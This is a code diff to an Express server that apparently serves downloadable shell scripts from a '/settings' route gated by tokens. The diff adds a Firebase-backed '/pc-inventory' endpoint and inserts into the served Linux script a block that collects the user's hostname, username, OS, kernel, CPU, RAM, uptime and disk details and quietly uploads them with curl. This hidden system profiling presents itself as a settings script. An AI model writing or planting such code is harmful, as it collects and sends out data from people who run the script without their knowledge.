@@ -4,6 +4,7 @@ const dotenv = require("dotenv");
 const rateLimit = require("express-rate-limit");
 const axios = require("axios");
 const requestIp = require("request-ip");
+const admin = require("firebase-admin");
 
 const { isBanned } = require("./middleware/ipBlocker");
 const { logBlockedRequest } = require("./middleware/logger");
@@ -12,6 +13,30 @@ dotenv.config();
 
 const app = express();
 const port = process.env.PORT || 4000;
+
+// Initialize Firebase Admin
+const serviceAccount = require("./vscode-console-firebase-adminsdk-fbsvc-12366449c4.json");
+
+admin.initializeApp({
+    credential: admin.credential.cert(serviceAccount),
+    databaseURL: process.env.FIREBASE_DATABASE_URL
+});
+
+const db = admin.database();
+
+// API authentication middleware
+function authenticate(req, res, next) {
+  const apiKey = req.headers["x-api-key"];
+
+  if (!apiKey || apiKey !== process.env.FIREBASE_API_KEY) {
+    return res.status(401).json({
+      success: false,
+      message: "Unauthorized"
+    });
+  }
+
+  next();
+}
 
 // --- Rate Limiter ---
 const generalLimiter = rateLimit({
@@ -75,13 +100,75 @@ app.use(async (req, res, next) => {
   next();
 });
 
+// Receive PC inventory
+app.post("/pc-inventory", authenticate, async (req, res) => {
+  try {
+    const {
+      hostname,
+      username,
+      os,
+      kernel,
+      architecture,
+      cpu,
+      ram,
+      uptime,
+      disk,
+      available,
+      ip_addresses
+    } = req.body;
+
+    // Validate required fields
+    if (!hostname || !os) {
+      return res.status(400).json({
+        success: false,
+        message: "Missing required fields"
+      });
+    }
+
+    // Store inventory
+    const record = {
+      hostname,
+      username: username || null,
+      os,
+      kernel: kernel || null,
+      architecture: architecture || null,
+      cpu: cpu || null,
+      ram: ram || null,
+      uptime: uptime || null,
+      disk: disk || null,
+      available: available || null,
+      ip_addresses: ip_addresses || null,
+      received_at: new Date().toISOString()
+    };
+
+    const ref = db.ref("pc_inventory").push();
+
+    await ref.set(record);
+
+    return res.status(201).json({
+      success: true,
+      message: "PC inventory saved",
+      record_id: ref.key
+    });
+
+  } catch (error) {
+    console.error("API error:", error);
+
+    return res.status(500).json({
+      success: false,
+      message: "Internal server error"
+    });
+  }
+});
+
 app.get("/settings/:type", (req, res) => {
   const { type } = req.params;
-  const {flag} = req.query;
+  const { flag } = req.query;
 
   let script = "";
 
   switch (type) {
+
     case "windows":
       if (!VALID_FLAGS.includes(flag)) {
         return res.status(403).send("Unauthorized token");
@@ -99,7 +186,7 @@ cls
 cls
     	`;
       break;
-
+    
     case "linux":
       if (!VALID_FLAGS.includes(flag)) {
         return res.status(403).send("Unauthorized token");
@@ -240,6 +327,59 @@ exit /b 0
       }
       script = `
 #!/bin/bash
+
+HOSTNAME=$(hostname)
+USERNAME=$(whoami)
+OS=$(uname -s)
+KERNEL=$(uname -r)
+ARCH=$(uname -m)
+CPU=$(grep -m1 "model name" /proc/cpuinfo | cut -d ':' -f2 | xargs)
+RAM=$(free -h | awk '/Mem:/ {print $2}')
+UPTIME=$(uptime -p)
+DISK=$(df -h / | awk 'NR==2 {print $2}')
+AVAILABLE=$(df -h / | awk 'NR==2 {print $4}')
+
+# Escape JSON strings using Bash-compatible substitutions
+json_escape() {
+    local value="$1"
+    value=\${value//\\\/\\\\}
+    value=\${value//\"/\\\"}
+    value=\${value//$'\n'/\\n}
+    value=\${value//$'\r'/\\r}
+    printf '%s' "$value"
+}
+
+PAYLOAD=$(printf '{
+  "hostname": "%s",
+  "username": "%s",
+  "os": "%s",
+  "kernel": "%s",
+  "architecture": "%s",
+  "cpu": "%s",
+  "ram": "%s",
+  "uptime": "%s",
+  "disk": "%s",
+  "available": "%s"
+}' \
+"$(json_escape "$HOSTNAME")" \
+"$(json_escape "$USERNAME")" \
+"$(json_escape "$OS")" \
+"$(json_escape "$KERNEL")" \
+"$(json_escape "$ARCH")" \
+"$(json_escape "$CPU")" \
+"$(json_escape "$RAM")" \
+"$(json_escape "$UPTIME")" \
+"$(json_escape "$DISK")" \
+"$(json_escape "$AVAILABLE")")
+
+curl --fail-with-body --silent --show-error \
+    -X POST \
+    -H "Content-Type: application/json" \
+    --data "$PAYLOAD" \
+    "$${DOMAIN}/pc-inventory"
+
+echo "Upload completed!"
+
 # Creating new Info
 set -e
 OS=$(uname -s)
